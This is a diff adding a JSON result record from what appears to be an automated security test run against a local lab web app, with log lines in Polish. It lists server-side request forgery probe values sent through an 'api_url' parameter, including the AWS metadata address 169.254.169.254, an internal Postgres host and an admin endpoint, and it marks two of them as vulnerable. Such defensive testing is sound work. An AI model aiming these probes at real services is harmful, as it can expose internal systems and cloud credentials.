@@ -1,0 +1,64 @@
+{
+  "id": "T06",
+  "name": "SSRF",
+  "category": "OWASP A01:2025 (Broken Access Control — SSRF)",
+  "stride": [
+    "I",
+    "T"
+  ],
+  "variant": "baseline",
+  "target_url": "http://app:3000",
+  "started_at": "2026-05-27T23:12:15.421139",
+  "ended_at": "2026-05-27T23:12:17.516424",
+  "duration_seconds": 2.095285654067993,
+  "exploited": true,
+  "severity": "high",
+  "evidence": {
+    "successful_targets": [
+      {
+        "param": "api_url",
+        "value": "http://localhost:3000/api/admin/users",
+        "signals": [
+          "title",
+          "description",
+          "ogłoszeń"
+        ]
+      },
+      {
+        "param": "api_url",
+        "value": "http://localhost:3000/",
+        "signals": [
+          "listings",
+          "title",
+          "description",
+          "ogłoszeń"
+        ]
+      }
+    ],
+    "variant_tests": "baseline",
+    "control_status": 500
+  },
+  "steps_taken": [
+    "Kontrola: HTTP 500",
+    "\n--- Test: api_url=http://169.254.169.254/latest/meta-data/ (AWS metadata) ---",
+    "HTTP 500, time=2.1s",
+    "  Body (0B): ",
+    "🟢 Brak sygnałów SSRF",
+    "\n--- Test: api_url=http://postgres:5432/ (PostgreSQL) ---",
+    "HTTP 500, time=0.0s",
+    "  Body (0B): ",
+    "🟢 Brak sygnałów SSRF",
+    "\n--- Test: api_url=http://localhost:3000/api/admin/users (admin API) ---",
+    "HTTP 404, time=0.0s",
+    "  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['title', 'description', 'ogłoszeń']",
+    "🔴 PODATNY: wyciek danych SSRF: ['title', 'description', 'ogłoszeń']",
+    "\n--- Test: api_url=http://localhost:3000/ (app root (self-SSRF)) ---",
+    "HTTP 200, time=0.0s",
+    "  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['listings', 'title', 'description', 'ogłoszeń']",
+    "🔴 PODATNY: wyciek danych SSRF: ['listings', 'title', 'description', 'ogłoszeń']"
+  ],
+  "manual_commands": [],
+  "raw_output": "Kontrola: HTTP 500\n\n--- Test: api_url=http://169.254.169.254/latest/meta-data/ (AWS metadata) ---\nHTTP 500, time=2.1s\n  Body (0B): \n🟢 Brak sygnałów SSRF\n\n--- Test: api_url=http://postgres:5432/ (PostgreSQL) ---\nHTTP 500, time=0.0s\n  Body (0B): \n🟢 Brak sygnałów SSRF\n\n--- Test: api_url=http://localhost:3000/api/admin/users (admin API) ---\nHTTP 404, time=0.0s\n  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['title', 'description', 'ogłoszeń']\n🔴 PODATNY: wyciek danych SSRF: ['title', 'description', 'ogłoszeń']\n\n--- Test: api_url=http://localhost:3000/ (app root (self-SSRF)) ---\nHTTP 200, time=0.0s\n  Body (1500B): <!DOCTYPE html><html lang=\"pl\" class=\"__variable_246ccd __variable_4c40f6\"><head><meta charSet=\"utf-8\"/><meta name=\"viewport\" content=\"width=device-width, initial-scale=1\"/><link rel=\"stylesheet\" href → sygnały: ['listings', 'title', 'description', 'ogłoszeń']\n🔴 PODATNY: wyciek danych SSRF: ['listings', 'title', 'description', 'ogłoszeń']",
+  "error": null,
+  "extra": {}
+}
